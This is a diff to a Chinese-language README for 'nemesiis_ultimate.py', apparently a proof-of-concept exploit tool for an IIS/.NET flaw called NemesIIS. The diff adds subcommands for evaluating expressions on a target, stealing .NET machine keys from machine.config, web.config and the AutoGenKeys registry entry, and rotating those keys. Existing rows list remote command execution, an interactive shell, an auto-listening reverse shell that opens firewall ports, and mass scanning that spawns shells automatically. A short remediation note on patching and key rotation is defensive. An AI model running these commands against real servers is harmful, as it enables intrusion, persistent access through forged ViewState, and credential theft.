@@ -71,7 +71,10 @@ poc/
 | `paths` | 打印内置 35 条载体路径表 | `python3 nemesiis_ultimate.py paths` |
 | `check` | 验证漏洞是否存在（X-Marker 响应头） | `python3 nemesiis_ultimate.py check -t http://目标` |
 | `exec` | 执行一条命令并回显（X-C 头传命令） | `python3 nemesiis_ultimate.py exec -t http://目标 -c whoami` |
-| `shell` | 交互式命令（逐条请求，无需回连） | `python3 nemesiis_ultimate.py shell -t http://目标` |
+| `eval` | 求值 VB 表达式（capyplivl 风格，如文件读取） | `python3 nemesiis_ultimate.py eval -t http://目标 --expr 'System.Environment.MachineName'` |
+| `steal-keys` | 窃取 .NET Machine Keys（machineKey + AutoGenKeys） | `python3 nemesiis_ultimate.py steal-keys -t http://目标` |
+| `rotate-keys` | 轮换 .NET Machine Keys（生成新 key + 输出替换命令） | `python3 nemesiis_ultimate.py rotate-keys -t http://目标` |
+| `shell` | 交互式命令（逐条请求，cwd 追踪） | `python3 nemesiis_ultimate.py shell -t http://目标` |
 | `rev` | 反弹 shell（自动监听、自动探测出口 IP、HTTP 载荷分发、防火墙自动放行） | `python3 nemesiis_ultimate.py rev -t http://目标 --lport 20099` |
 | `scan` | 批量扫描（命中即停、自动弹 shell） | `python3 nemesiis_ultimate.py scan -f targets.csv --lport 20099` |
 
@@ -189,7 +192,31 @@ python3 nemesiis_ultimate.py scan -f targets.csv --lport 20099
 
 ---
 
-## 🔗 关键参考
+## 🔑 Machine Keys 窃取与轮换
+
+攻击者在利用 NemesIIS 后会窃取 `.NET` machine keys，凭伪造 ViewState 可在打补丁后重新进场。终极版内置两个自动化子命令：
+
+### `steal-keys` —— 窃取现有 keys
+```bash
+python3 nemesiis_ultimate.py steal-keys -t http://目标
+```
+自动尝试读取：
+- `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config`
+- `C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config`
+- `C:\inetpub\wwwroot\web.config`
+- 注册表 `HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys`
+
+### `rotate-keys` —— 生成新 key 并输出替换命令
+```bash
+python3 nemesiis_ultimate.py rotate-keys -t http://目标
+```
+输出新的 validationKey 和 decryptionKey，以及在目标服务器上以管理员身份执行的 PowerShell 替换命令。
+
+⚠️ **重要**：IIS 应用池身份通常没有 HKLM 写权限，`rotate-keys` 只能生成新 key，需在目标服务器上以 SYSTEM/Administrator 身份手动执行替换命令，并重启 IIS。
+
+**打补丁 + 重启 IIS + rotate machine keys 三步缺一不可**，否则攻击者凭旧 key 仍可伪造 ViewState 重新进入。
+
+---
 
 - **Searchlight Writeup**: https://www.slcyber.io/research/nemesiis-writeup
 - **offseq Toolkit**: https://github.com/offseq/nemesiis-check
